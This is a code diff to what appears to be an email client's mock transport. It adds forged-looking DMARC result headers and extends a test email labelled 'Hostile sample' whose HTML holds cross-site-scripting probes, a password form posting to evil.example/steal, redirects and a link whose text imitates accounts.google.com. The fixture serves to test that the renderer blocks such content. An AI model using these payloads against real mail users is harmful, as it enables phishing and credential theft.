@@ -472,8 +472,11 @@ fn raw(m: Mail) -> Vec<u8> {
         .parent
         .map(|p| format!("In-Reply-To: <{p}>\r\nReferences: <{p}>\r\n"))
         .unwrap_or_default();
+    // As Gmail would add it, except for the sample that only pretends.
+    let domain = m.from.rsplit('@').next().unwrap_or("").trim_end_matches('>');
+    let checked = if m.id.starts_with("bad-") { "fail" } else { "pass" };
     format!(
-        "From: {}\r\nTo: {}\r\nSubject: {}\r\nMessage-ID: <{}>\r\n{parent}{}",
+        "Authentication-Results: mx.google.com; dmarc={checked} header.from={domain}\r\nFrom: {}\r\nTo: {}\r\nSubject: {}\r\nMessage-ID: <{}>\r\n{parent}{}",
         m.from,
         m.to,
         m.subject,
@@ -529,7 +532,7 @@ impl MockTransport {
 
         add(Mail {
             from: "\"Account Security\" <alert@secure-login.example>", to: me, subject: "Hostile sample: nothing here should run", id: "bad-1@secure-login.example", parent: None,
-            rest: html("<p id=\"probe\">If the app is safe, this paragraph is all that happens.</p><script>document.getElementById('probe').textContent='SCRIPT RAN';parent.document.title='SCRIPT RAN'</script><img src=x onerror=\"document.body.textContent='SCRIPT RAN'\"><svg onload=\"alert(1)\"></svg><form action=\"https://evil.example/steal\"><input name=\"password\" placeholder=\"Password\"><button>Verify</button></form><iframe src=\"https://evil.example\"></iframe><meta http-equiv=\"refresh\" content=\"0;url=https://evil.example\"><a href=\"javascript:alert(1)\">Script link</a> <a href=\"https://evil.example/login\">https://accounts.google.com</a><div style=\"position:fixed;top:0;left:0;width:100%;height:20px;background:url(https://evil.example/css.png)\"></div>"),
+            rest: html("<p id=\"probe\">If the app is safe, this paragraph is all that happens.</p><script>document.getElementById('probe').textContent='SCRIPT RAN';parent.document.title='SCRIPT RAN'</script><img src=x onerror=\"document.body.textContent='SCRIPT RAN'\"><svg onload=\"alert(1)\"></svg><form action=\"https://evil.example/steal\"><input name=\"password\" placeholder=\"Password\"><button>Verify</button></form><iframe src=\"https://evil.example\"></iframe><meta http-equiv=\"refresh\" content=\"0;url=https://evil.example\"><a href=\"javascript:alert(1)\">Script link</a> <a href=\"https://evil.example/login\">https://accounts.google.com</a><div style=\"position:fixed;top:0;left:0;width:100%;height:20px;background:url(https://evil.example/css.png)\"></div><img src=\"https://evil.example/badge.png\" width=\"90\" height=\"30\" alt=\"Verified\">"),
         }, &["INBOX", "UNREAD"], 130, None);
 
         add(Mail {
